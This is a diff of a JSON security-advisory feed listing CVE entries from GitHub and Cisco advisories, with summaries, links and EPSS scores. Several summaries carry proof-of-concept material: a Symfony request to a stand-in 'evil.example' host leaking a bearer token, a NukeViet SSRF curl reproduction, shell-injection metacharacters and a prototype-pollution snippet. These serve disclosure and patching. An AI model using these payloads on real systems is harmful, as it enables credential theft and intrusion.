+      "published": "2026-12-01T21:26:51Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -573,7 +479,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-94562"
+        "CVE-2026-123125"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -584,16 +490,46 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.01041,
-      "epss_percentile": 0.63346,
+      "epss": 0.00207,
+      "epss_percentile": 0.11454,
+      "stack_match": [
+        "linux"
+      ]
+    },
+    {
+      "id": "CVE-2026-121971",
+      "title": "Symfony: ScopingHttpClient Sends the Credentials of Its Default Scope to Other Origins Through Network-Path References",
+      "summary": "### Description\n\n`ScopingHttpClient` applies the options of a scope, such as `auth_bearer`, `auth_basic`, `headers` or `local_cert`, to the URLs that match that scope only. A relative URL is resolved against the `base_uri` of the default scope, and the options of that scope were merged before the URL was resolved. A network-path reference such as `//evil.example/steal` carries its own host: it resolves to a URL outside of the base URI's origin, which no scope matches, yet it kept the merged options, so the request was sent to that host with the credentials of the default scope. The absolute spelling of the same URL, `https://evil.example/steal`, gets none of them.\n\n```php\n$client = ScopingHttpClient::forBaseUri(HttpClient::create(), 'https://api.example.com/', [\n    'auth_bearer' => 'secret',\n]);\n\n$client->request('GET', '//evil.example/steal'); // sent to evil.example with \"Authorization: Bearer secret\"\n```\n\nThis is how `HttpClient::createForBaseUri()` builds its client, and how the scoped clients configured with a `base_uri` under `framework.http_client.scoped_clients` are built. An application is exposed when an attacker controls the beginning of a URL passed to such a client, for example a path taken from user input or a URL taken from a remote API response. The same happened for another port or a user-info part on the same host, and when the resolved URL matched another scope, the credentials of the default scope were sent instead of that scope's own.\n\n### Resolution\n\nAfter resolving a relative URL against the base URI of the default scope, `ScopingHttpClient` now compares the scheme and authority of the result with those of the base URI, parsed the way the request is sent. When they differ, the options of the default scope are dropped and the URL is matched against the scopes as if it had been passed in its absolute form. Relative URLs that stay on the scheme and authority of the base URI keep the options, including those that resolve outside of its path.\n\nThe",
+      "link": "https://github.com/advisories/GHSA-gq53-v8w2-gjhj",
+      "published": "2026-12-01T21:25:28Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-121971"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00312,
+      "epss_percentile": 0.25994,
       "stack_match": []
     },
     {
-      "id": "CVE-2026-94561",
-      "title": "NukeViet: Pre-authentication SSRF via incomplete X-Forwarded-Host fix",
-      "summary": "## Summary\n\nNukeViet 4.6.00 remains vulnerable to pre-authentication SSRF despite the fix for CVE-2026-55372 / GHSA-4chg-4752-w88r.\n\nThe fix validates the host derived from `X-Forwarded-Host`, but NukeViet separately retains the ordinary `Host` header as `NV_SERVER_NAME`. During server-information cache initialization, `set_ini_file()` constructs a cURL URL from this unvalidated value and sends the request before validating it.\n\nAn unauthenticated attacker can supply the legitimate configured domain in `X-Forwarded-Host` while placing an attacker-selected destination in `Host`.\n\n## Affected version\n\n- NukeViet 4.6.00\n- Commit: `f47de5cd6577d0d49449754be9bafe9081be4981`\n- No authentication required\n\n## Root cause\n\n- `Server.php` stores `Host` and `X-Forwarded-Host` separately.\n- `mainfile.php` performs the early allowlist check only on the value derived from `X-Forwarded-Host`.\n- `ini.php` uses the unvalidated ordinary host in an outbound cURL request and follows redirects.\n- The ordinary host is rejected only after the outbound request has occurred.\n\n## Reproduction\n\nUse a fresh callback host reachable from the NukeViet server:\n\n```bash\ncurl --http1.1 -i http://TARGET/ \\\n  -H 'Host: FRESH_CALLBACK_HOST' \\\n  -H 'X-Forwarded-Host: LEGITIMATE_DOMAIN' \\\n  -H 'Connection: close'\n```\n\nNo session cookie or credentials are required. A `400 Bad Request` response is expected because the SSRF occurs before the late host rejection.\n\nThe callback receives:\n\n```http\nPOST /index.php HTTP/1.1\nHost: FRESH_CALLBACK_HOST\nReferer: http://LEGITIMATE_DOMAIN\nContent-Type: application/x-www-form-urlencoded\n\n__serverInfoUpdate=1\n```\n\n## Verified impact\n\nIn a controlled test, the callback server returned:\n\n```http\nHTTP/1.1 302 Found\nLocation: http://PRIVATE_IP:8081/internal/admin/reload?source=ssrf-proof\n```\n\nNukeViet followed the redirect, and the private service received:\n\n```http\nGET /internal/admin/reload?source=ssrf-proof HTTP/1.1\nHost: PRIVATE_IP:8081\n```\n\nThis proves that an unauthent",
-      "link": "https://github.com/advisories/GHSA-8xch-674f-grqr",
-      "published": "2026-11-30T20:30:45Z",
+      "id": "CVE-2026-122053",
+      "title": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects",
+      "summary": "### Description\n\n`ObjectNormalizer::isAllowedAttribute()` treats any attribute name containing `.` (and, from 6.4, `[`) as writable, and `setAttributeValue()` hands the name straight to `PropertyAccessor::setValue()`, which parses it as a property path and traverses into the nested object.\n\nA payload key such as `customer.admin` therefore writes to `$order->customer->admin`, bypassing the `#[Ignore]` metadata of the nested class. That metadata is only consulted when the nested object is denormalized in its own right, never when it is reached through a path. `#[Groups]` restrictions are not bypassed: the path is only accepted when no groups are passed in the context, and then groups restrict nothing.\n\nNo allowlist stands in the way. When the root class carries no `#[Ignore]` and no `#[Groups]`, `AbstractNormalizer::getAllowedAttributes()` returns `false` and every key in the payload is let through:\n\n```json\n{\"customer\": {\"name\": \"Mallory\"}, \"qty\": 1, \"customer.admin\": true}\n```\n\nThe first key denormalizes `customer` normally, honouring `#[Ignore]` on `admin`. The third key takes the path fast lane and sets `admin` anyway.\n\nApplications that bind untrusted input to objects are affected, including controllers using `#[MapRequestPayload]` or `#[MapQueryString]`, whose default normalizer is `ObjectNormalizer`. With `OBJECT_TO_POPULATE`, as used for partial updates, the traversal reaches an already hydrated entity graph and the modified field may be persisted.\n\nBecause `PropertyAccessor` resolves a path segment against public methods as well as properties, a segment matching a public method name invokes that method with the attacker's value.\n\nThe path support itself is deliberate: class metadata may declare an attribute whose name is a property path and expose it under a `serialized_name`. Only paths that no mapping ever declared are a problem.\n\n### Resolution\n\nA property path is accepted only when the class metadata declares an attribute of that exact name. Declared path",
+      "link": "https://github.com/advisories/GHSA-hqp2-7rr8-hf26",
+      "published": "2026-12-01T21:24:11Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -601,7 +537,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-94561"
+        "CVE-2026-122053"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -612,16 +548,16 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00558,
-      "epss_percentile": 0.40221,
+      "epss": 0.00327,
+      "epss_percentile": 0.27877,
       "stack_match": []
     },
     {
-      "id": "CVE-2026-129995",
-      "title": "mcp-ssh-manager: Remote code execution (RCE) via command injection in the backup subsystem",
-      "summary": "## Summary\n\n`src/backup-manager.js` builds shell command strings for the `ssh_backup_*` tools by concatenating **caller-controlled tool arguments** (`database`, `dbUser`, `dbPassword`, `dbHost`, `backupDir`, `paths`, `exclude`, \u2026) directly into the string with **no shell escaping**. The resulting string is passed to `ssh.execCommand()`, which runs it through the remote server's login shell. An argument that contains shell metacharacters (`;`, `$(...)`, backticks, `|`) therefore executes arbitrary commands on the target server. **This is a remote code execution (RCE) vulnerability**: an attacker who controls the tool arguments gains arbitrary command execution on every remote server the MCP instance manages, running as the configured SSH user.\n\nThis is the **same vulnerability class** that was fixed for the database helpers in **CVE-2026-77383 / GHSA-4jx9-2fwj-pg4j**. That fix added a centralized `shellQuote()` and was applied to `src/database-manager.js` (the `ssh_db_*` tools) **only**. The parallel builders in `src/backup-manager.js` (the `ssh_backup_*` tools) were not covered and remain vulnerable in the current release, **v3.8.0**.\n\n```\n$ grep -c shellQuote src/database-manager.js src/backup-manager.js\nsrc/database-manager.js:95        <- fixed (CVE-2026-77383)\nsrc/backup-manager.js:0           <- NOT fixed\n```\n\n## Affected component\n\n- Package: `mcp-ssh-manager` (npm), repository `bvisible/mcp-ssh-manager`\n- Affected versions: **<= 3.8.0** (latest at time of report)\n- File: `src/backup-manager.js` (all builders); reached from the tool handlers in `src/index.js`\n- CWE-78: Improper Neutralization of Special Elements used in an OS Command (OS command injection)\n- Impact: **Remote Code Execution (RCE)** on managed remote servers \u2014 arbitrary OS command execution as the configured SSH user\n\n## Details\n\nEvery builder in `src/backup-manager.js` interpolates arguments without escaping. Example \u2014 `buildMySQLDumpCommand`:\n\n```js\nlet command = 'mysqldump';\nif (user)     com",
-      "link": "https://github.com/advisories/GHSA-qwwm-vrm9-4mw8",
-      "published": "2026-11-30T20:02:31Z",
+      "id": "CVE-2026-58250",
+      "title": "NATS Server: Denial of service via repeated pre-authentication leafnode INFO messages",
+      "summary": "### Background\n\nNATS.io is a high performance open source pub-sub distributed communication technology, built for the cloud, on-premise, IoT and edge computing.\n\nThe NATS Server supports leafnode connections between servers.\n\n### Problem Description\n\nAn unauthenticated peer with network access to a leafnode listener with compression enabled could crash the server during the pre-authentication leafnode handshake.\n\nThe issue occurs after repeated leafnode `INFO` protocol messages before a leafnode connection had completed authentication and account setup. Certain state expected later in the handshake could be nil and then later dereferenced, causing a process panic.\n\n### Affected Versions\n\nVersions v2.12.7, v2.11.16 and below are vulnerable. The issue is fixed in v2.12.8 and v2.11.17.\n\n### Workarounds\n\nDisabling leafnode compression can mitigate the issue until fixed versions are deployed.\n\n### Resources\n\n * GHSA advisory: <https://github.com/nats-io/nats-server/security/advisories/GHSA-3g5q-cfh2-cq67>\n * Credit: Koda Reef",
+      "link": "https://github.com/advisories/GHSA-3g5q-cfh2-cq67",
+      "published": "2026-12-01T21:20:07Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -629,7 +565,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-129995"
+        "CVE-2026-58250"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -640,64 +576,8 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.01235,
-      "epss_percentile": 0.69046,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-86017",
-      "title": "isomorphic-git: Arbitrary File Write via Symlink",
-      "summary": "### Summary\nThere is an **arbitrary file write vulnerability** in `isomorphic-git` (verified on `v1.38.7`). When applying tree changes during `git cherry-pick`, the helper `applyTreeChanges` materializes files by joining the worktree root with the entry path and writing the blob contents, but it never checks whether any leading path component is a symbolic link. An attacker who can cause a victim repository to contain a tracked symlink such as `link -> /` can later supply a cherry-pick tree containing `link/tmp/<file>`; `isomorphic-git` follows the symlink and writes the file outside the worktree. This vulnerability may lead to remote code execution, privilege escalation, data corruption, or denial of service.\n\n### Details\nThe vulnerable logic is in `applyTreeChanges` at `src/utils/walkerToTreeEntryMap.js:260-295`. For every changed blob it builds the on-disk path and writes it directly:\n\n```javascript\n// src/utils/walkerToTreeEntryMap.js:260-295\n// apply the changes to work dir\nawait acquireLock({ fs, gitdir, dirRemoved, ops }, async () => {\n  for (const op of ops) {\n    const currentFilepath = join(dir, op.filepath)\n    switch (op.method) {\n      // ...\n      case 'write':\n        // only writes if file is not in the removedDirs\n        if (\n          !dirRemoved.some(removedDir =>\n            currentFilepath.startsWith(removedDir)\n          )\n        ) {\n          const { object } = await _readObject({\n            fs,\n            cache: {},\n            gitdir,\n            oid: op.oid,\n          })\n          // just like checkout, since mode only applicable to create, not update, delete first\n          if (await fs.exists(currentFilepath)) {\n            await fs.rm(currentFilepath)\n          }\n          await fs.write(currentFilepath, object) // only handles regular files for now\n        }\n        break\n    }\n  }\n})\n```\n\n`join(dir, op.filepath)` produces a path such as `/victim/link/tmp/isomorphic-git-poc-01`. When `link` is a tracked symlink to `/`, the subsequen",
-      "link": "https://github.com/advisories/GHSA-pvh8-4vwp-j58p",
-      "published": "2026-11-30T20:00:55Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-86017"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00583,
-      "epss_percentile": 0.41883,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-61832",
-      "title": "NukeViet CMS: PHP Object Injection to RCE in extension store via unverified HTTP response",
-      "summary": "### Impact\n\n**PHP Object Injection leading to Remote Code Execution (RCE).**\n\nThe extension/store management handlers deserialize an HTTP response body with an unrestricted `unserialize()` (no `allowed_classes` restriction), while the bundled HTTP client disables TLS certificate verification by default. Because the certificate of the remote endpoint is not validated, a network / man-in-the-middle (MITM) attacker positioned on the path to the store endpoint (e.g. via DNS spoofing, a hostile/shared network, or a compromised resolver/upstream) can substitute the response body with an attacker-chosen PHP serialized payload.\n\nOn deserialization, the payload instantiates an in-tree POP gadget (`GuzzleHttp\\Cookie\\FileCookieJar`), whose destructor writes attacker-controlled content to an attacker-chosen path. This allows writing a `.php` file under the web root and achieving arbitrary code execution as the web-server user (full site and database\ncompromise, persistence, lateral movement).\n\n**Who is impacted:** NukeViet 4.x installations. Exploitation requires two preconditions:\n(1) an attacker able to intercept/alter the server's outbound traffic to the store endpoint, and (2) a privileged administrator (GODADMIN) performing a routine store action (opening the store list, install, update, or detail). The attacker does not need an account on the target.\n\n### Patches\n\nYes. The issue is fixed by two complementary hardening measures:\n\n- **Safe deserialization:** all `unserialize()` calls on internal/remote data now disallow\n  object instantiation via `['allowed_classes' => false]` (exposed as the\n  `NV_UNSERIALIZE_SAFE` constant). The affected payloads are arrays/scalars only, so the\n  change is behaviour-preserving.\n- **TLS verification:** certificate verification is enabled by default in the HTTP client,\n  and the URL-check helper now verifies peer/host across its cURL, `get_headers` and\n  `stream_socket` transports using the shipped CA bundle.\n\nUsers should upgrade to the pa",
-      "link": "https://github.com/advisories/GHSA-9xfw-vx6g-wpmm",
-      "published": "2026-11-30T19:55:15Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-61832"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00596,
-      "epss_percentile": 0.42596,
+      "epss": 0.00505,
+      "epss_percentile": 0.44722,
       "stack_match": []
     },
     {
@@ -705,7 +585,7 @@
       "title": "Vulnerabilities in nginx Affecting Cisco Products: November 2026",
       "summary": "On November 18, 2026, nginx announced the availability of a fix for multiple critical vulnerabilities in nginx that could lead to remote code execution. These vulnerabilities affect nginx releases 1.9.5 through 1.31.8 and is fixed in releases 1.31.9 (mainline) and 1.30.7 (stable). These vulnerabilities were identified by the following CVEs: CVE-2026-113425: NGINX ngx_mail_proxy_module vulnerability CVE-2026-121810: NGINX ngx_http_v3_module vulnerability CVE-2026-123007: NGINX ngx_http_v2_module vulnerability CVE-2026-123633: NGINX ngx_http_v2_module vulnerability CVE-2026-123634: NGINX resolver vulnerability For more information, see the nginx Security Advisories . This advisory will be updated as additional information becomes available. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s Security Impact Rating: High CVE: CVE-2026-113425,CVE-2026-121810,CVE-2026-123007,CVE-2026-123633,CVE-2026-123634",
       "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
-      "published": "2026-11-30T19:55:07+00:00",
+      "published": "2026-12-01T19:55:40+00:00",
       "source": "Cisco Security Advisories (PSIRT)",
       "tags": [
         "network",
@@ -730,17 +610,17 @@
       "is_high_severity": true,
       "is_priority_product": false,
       "epss": 0.46134,
-      "epss_percentile": 0.99104,
+      "epss_percentile": 0.98836,
       "stack_match": [
         "nginx"
       ]
     },
     {
-      "id": "CVE-2026-77383",
-      "title": "mcp-ssh-manager: Command injection in database helpers (ssh_db_list / ssh_db_dump / ssh_db_import)",
-      "summary": "### Impact\n\nEvery `ssh_db_*` tool argument \u2014 `database`, `table`, `collection`, output/input file paths, and the `user` / `host` / `port` / `password` connection fields \u2014 arrives from tool-call parameters and was interpolated directly into a **shell-evaluated** command string in `src/database-manager.js`. A caller able to invoke a database tool with a crafted value (`$(...)`, backticks, `; cmd`, `| cmd`, `&& cmd`, bare `> file`) achieves **arbitrary command execution on the configured SSH target**, under the account the MCP server uses.\n\nThe strongest path is **`ssh_db_list`**: it is documented and classified as read-only, so it remained **allowed in the `readonly` and `restricted`** per-server security modes while still reaching an injectable builder \u2014 bypassing the boundary those modes are meant to enforce. `ssh_db_dump` / `ssh_db_import` are blocked in `readonly` but remain injectable in the default `unrestricted` mode.\n\nThe earlier v3.6.5 fix (#44) only hardened `ssh_db_query`'s query *text* via a single-quoted heredoc; the list/dump/import/restore builders \u2014 and the query builders' connection flags \u2014 were not covered.\n\n### Patches\n\nFixed in **3.6.7**. A centralized `shellQuote()` (single-quote wrapping + `'\\''` escaping) now wraps every interpolated caller-controlled value across all 15 database builders. The MySQL list-tables database is passed as a shell-quoted positional argument instead of an interpolated `USE <db>` SQL clause.\n\n### Workarounds\n\nUpgrade to 3.6.7. If applications cannot upgrade immediately, avoid exposing the `ssh_db_*` tools (disable the `database` tool group) and do not rely on `readonly` / `restricted` modes to contain a caller that can reach `ssh_db_list`.\n\n### Credits\n\nResponsibly disclosed by **Ugur Ozer, Aeon AI Risk Management** (http://airiskmanagement.ca). mcp-ssh-manager thanks them for the private, well-documented report.",
-      "link": "https://github.com/advisories/GHSA-4jx9-2fwj-pg4j",
-      "published": "2026-11-30T19:52:11Z",
+      "id": "CVE-2026-140014",
+      "title": "cookie: Private cookie nonces can repeat in processes that fork",
+      "summary": "## Who is affected\n\nOnly applications that call `fork()` and then add private (encrypted) cookies on the thread that forked, in more than one of the resulting processes. This is an uncommon way to deploy a Rust web application. In particular:\n\n * **Rocket is not affected.**\n * **axum is not affected as normally run.** It is affected only when an application forks worker processes itself and runs each on a current-thread runtime. See \"Rocket and axum\" below.\n * Applications that never fork are not affected. This includes all applications on Windows.\n * Signed cookies (`SignedJar`) are not affected.\n\nThe exact conditions are listed under \"Conditions\" below.\n\n## Description\n\nPrivate cookies are sealed with AES-256-GCM using a random 96-bit nonce. Affected versions drew the nonce from `rand`'s thread-local generator, `rand::thread_rng()`. That generator hands out bytes from an internal buffer and only notices that the process has forked when the buffer is refilled. A process that forks therefore continues, in both the parent and the child, from the same buffered bytes, and the private cookies sealed first on each side of the fork use the same nonces.\n\n## Impact\n\nReusing a nonce under the same key breaks AES-GCM. From two private cookies that share a nonce, an attacker can:\n\n * recover the XOR of the two plaintexts, and thus either plaintext if the other is known, and\n * recover the GHASH authentication key and forge private cookies, with a name and value of their choosing, that the application accepts as authentic.\n\nThe nonce is the first 12 bytes of a private cookie's (base64-decoded) value, so a repeated nonce is visible to anyone who holds two such cookies.\n\nExploitation requires the uncommon deployment described above, and only the first private cookies added after a fork are affected: at most 21 per process. An attacker must obtain two of them, from two different processes.\n\n## Conditions\n\nAll of the following must hold:\n\n 1. The target is a Unix-like system and th",
+      "link": "https://github.com/advisories/GHSA-8wcq-xq25-7fhm",
+      "published": "2026-12-01T19:00:12Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -748,7 +628,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-77383"
+        "CVE-2026-140014"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -759,74 +639,18 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00733,
-      "epss_percentile": 0.5038,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-69217",
-      "title": "http4s: Ember Server Accepts Duplicate Content-Length Headers",
-      "summary": "Ember's HTTP/1.1 parser accepts a request that carries two `Content-Length` headers with differing values, accepting the latter value.  [RFC 9112 \u00a76.3](https://www.rfc-editor.org/info/rfc9112/#section-6.3-2.5) requires a recipient to respond `400` (Bad Request) and close the connection. \n\nWhen an Ember server is deployed behind a intermediary that frames on a different occurrence of the header, HTTP request smuggling (CL.CL desync) is possible.\n\n## Impact\n\n### Server\n\nThe server is vulnerable to HTTP request smuggling when deployed as an origin behind an intermediary that maintains keep-alive connections and frames requests using a different Content-Length value than Ember, which uses a last-wins policy.\n\n- Front-end security bypass: the smuggled request reaches paths the intermediary might have blocked, with attacker-chosen method and headers.\n- Cross-user request hijack: a dangling smuggled prefix concatenates with the next victim's request on the shared backend socket, capturing its sensitive headers (e.g., `Cookie` or `Authorization`).\n- Cache poisoning: the smuggled response is associated with the next request key in a caching proxy.\n\n### Client\n\nThe same parser is used by the client and applies to the response path.  The threat is narrower and less severe than the server:\n\n- The upstream server (origin or intermediary) must be malicious or compromised.\n- The client must be deployed as a proxy shared across multiple downstream consumers.  If the misframed bytes are attached to a different downstream user's request on a pooled connection, cross-user response hijack or cache poisoning are possible.\n\n## Preconditions\n\n- Any `EmberServerBuilder` HTTP/1.1 config behind an intermediary\n- Unauthenticated remote attacker able to reach the intermediary\n- That intermediary forwards at least two differing `Content-Length` headers without rejecting and frames on a different occurrence of the header\n- Intermediary keeps persistent upstream connections\n\n## Patches\n\nThe issue",
-      "link": "https://github.com/advisories/GHSA-p83c-4wj9-p6w9",
-      "published": "2026-11-30T18:41:03Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-69217"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00499,
-      "epss_percentile": 0.35689,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-137182",
-      "title": "Tinyauth: Nginx authentication bypass via spoofed X-Original-URL header",
-      "summary": "**Summary**\n\nTinyauth's Nginx forward-auth endpoint trusts the client-supplied `X-Original-URL` header when determining which application's access controls to enforce. This allows an attacker to bypass authentication by referencing another application's public path or bypass application-specific access restrictions by referencing an application they are authorized to access.\n\n**Who is impacted**\n\nInstances using Tinyauth's `/api/auth/nginx` endpoint with Nginx or Nginx Proxy Manager configurations that do not explicitly overwrite or remove the `X-Original-URL` header. Both unauthenticated users and authenticated users with restricted application access may exploit this vulnerability.\n\n**Temporary mitigation**\n\nAdministrators should configure Nginx to remove the client-supplied `X-Original-URL` header before forwarding authorization requests to Tinyauth.\n\nAdd the following directive inside the Nginx location handling Tinyauth authentication requests:\n\n```nginx\nproxy_set_header X-Original-URL \"\";\n```\n\nEnsure that the reverse proxy continues to supply the correct `X-Forwarded-Host`, `X-Forwarded-Proto`, and `X-Forwarded-Uri` headers. This mitigation applies to configurations using these forwarded headers rather than those that require a proxy-generated `X-Original-URL`.",
-      "link": "https://github.com/advisories/GHSA-vx8c-f5hh-c8pf",
-      "published": "2026-11-30T18:03:20Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-137182"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.00435,
+      "epss_percentile": 0.39542,
       "stack_match": [
-        "nginx"
+        "windows"
       ]
     },
     {
-      "id": "CVE-2026-69200",
-      "title": "node-opcua-client is vulnerable to prototype pollution via fieldsToJson()",
-      "summary": "### Summary\n\nA Prototype Pollution vulnerability exists in `node-opcua-client@2.144.0` due to an unsafe internal implementation of the `fieldsToJson()` function, which allows attackers to inject malicious properties into the global prototype chain via unsanitized field names.\n\nAlthough [CVE-2024-57086](https://nvd.nist.gov/vuln/detail/CVE-2024-57086) addressed this issue in the `node-opcua-alarm-condition` package, this is a **distinct vulnerability** in `node-opcua-client` which implements its own `fieldsToJson()` logic.\n\n---\n\n### Details\n\nIn `node-opcua-client@2.144.0`, the internal file `client_alarm.ts` contains a method `fieldsToJson()` that performs direct assignments like:\n\n```ts\noutput[field] = value;\n```\n\n### PoC\n```javascript\nimport { fieldsToJson } from 'node-opcua-client/dist/alarms_and_conditions/client_alarm.js';\n\nconsole.log(\"Before:\", JSON.stringify({}.__proto__));\n\nfieldsToJson([\"__proto__.pollutedKey\"], [{ value: { value: \"pollutedValue\" } }]);\n\nconsole.log(\"After:\", JSON.stringify({}.__proto__));\n\n// Cleanup\ndelete Object.prototype.pollutedKey;\n```\n\n\n### Impact\nThis vulnerability allows attackers to perform Prototype Pollution, which may lead to Denial of Service (DoS), logic corruption, or even arbitrary code execution if polluted keys reach sensitive paths. Applications that use node-opcua-client and expose user-controlled data to fieldsToJson() are at risk.",
-      "link": "https://github.com/advisories/GHSA-cv5q-7543-48q4",
-      "published": "2026-11-30T17:33:43Z",
+      "id": "CVE-2026-140099",
+      "title": "Forge: RSA multi-prime private keys are read as two-prime keys, and signatures leak a factor of the modulus",
+      "summary": "### Summary\n\n`pki.privateKeyFromPem()` and `pki.privateKeyFromAsn1()` ignore the RSAPrivateKey version and the otherPrimeInfos field, so a multi-prime RSA key is read with only its first two primes. Signatures made with such a key are invalid, and each one reveals a factor of the modulus to anyone who sees it. Fixed in node-forge 1.4.4.\n\n### Details\n\nRFC 8017 (A.1.2) allows RSA private keys with more than two primes: version 1, with the extra primes in `otherPrimeInfos`. node-forge only supports two-prime keys, but `pki.privateKeyFromAsn1()` in `lib/rsa.js` (used by `pki.privateKeyFromPem()`, PKCS#8 and PKCS#12 key parsing) never checked the version, and ASN.1 validation ignores the extra field. A multi-prime key is therefore read as if it were a two-prime key with modulus n, primes p and q, and the CRT values for p and q.\n\nforge's private-key operation uses the CRT with p and q, so its result is correct modulo p*q but not modulo the remaining primes. For a signature s made this way, s^e equals the encoded message modulo p*q but not modulo n, so gcd(s^e - EM, n) = p*q, where EM is the PKCS#1 encoding of the signed message, which a verifier can compute. One signature therefore splits n into p*q and the product of the other primes. For a three-prime key (the usual case; OpenSSL with `rsa_keygen_primes:3`) this reveals the third prime and leaves a two-prime modulus of about two thirds of the size: for a 2048-bit key, a 1366-bit RSA modulus instead of 2048 bits.\n\nDecryption with such a key fails, and the signatures don't verify, so applications that use a multi-prime key with forge see errors immediately. Keys generated by forge, by OpenSSL by default, by Node.js and by most other tools are two-prime and not affected.\n\nThe fix rejects RSAPrivateKeys with a version other than 0 or with otherPrimeInfos (\"Only two-prime RSAPrivateKey version 0 is supported.\"). This also rejects two-prime keys with an invalid version, as reported in https://github.com/digitalbazaar/forge/is",
+      "link": "https://github.com/advisories/GHSA-w73w-hhm4-q25p",
+      "published": "2026-12-01T18:42:05Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -834,7 +658,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-69200"
+        "CVE-2026-140099"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -845,26 +669,54 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00346,
-      "epss_percentile": 0.20624,
+      "epss": 0.00281,
+      "epss_percentile": 0.22088,
+      "stack_match": [
+        "node.js"
+      ]
+    },
+    {
+      "id": "CVE-2026-140012",
+      "title": "Terser: Input sourcemap sourcesContent leaks, revealing input source code",
+      "summary": "### Impact\n\nLeakage of user source code, which may include comments, constants with secret tokens, etc.\n\nWhen using Terser with an input sourcemap (sourceMap.content), and this input sourcemap has original source information (`sourcesContent`), Terser leaks this `sourcesContent` into the output, even when the user specified `includeSources: false` to opt-out.\n\n### Details\n\nTo help developers debug their JS applications, Terser's minify function reads and produces [source maps](https://developer.mozilla.org/en-US/docs/Glossary/Source_map).\n\nTo minify a JS file that has a corresponding source map, and generate a source map in turn, we call Terser's minify function like so:\n\n```js\nconst out = await minify(INPUTFILE, {\n    sourceMap: {\n        content: INPUTMAP,\n    },\n});\nout.map // output source map\n```\n\nSource maps may contain the content of files, in their `sourcesContent` property. Files which may include secrets.\n \nTerser shouldn't include `sourcesContent` by default, unless we pass `includeSources: true` under `sourceMap` options.\n\nBut it does include the `sourcesContent` of  the INPUTMAP even if `includeSources: false`, which is the leak we're discussing.\n\n### Patches\n\nThe problem will be patched in version `5.51.3`, and `4.8.2`.\n\n### Workarounds\n\nDo not use an input sourcemap (`sourceMap.content` option).",
+      "link": "https://github.com/advisories/GHSA-6jpm-p5cq-9q44",
+      "published": "2026-12-01T18:35:11Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-140012"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
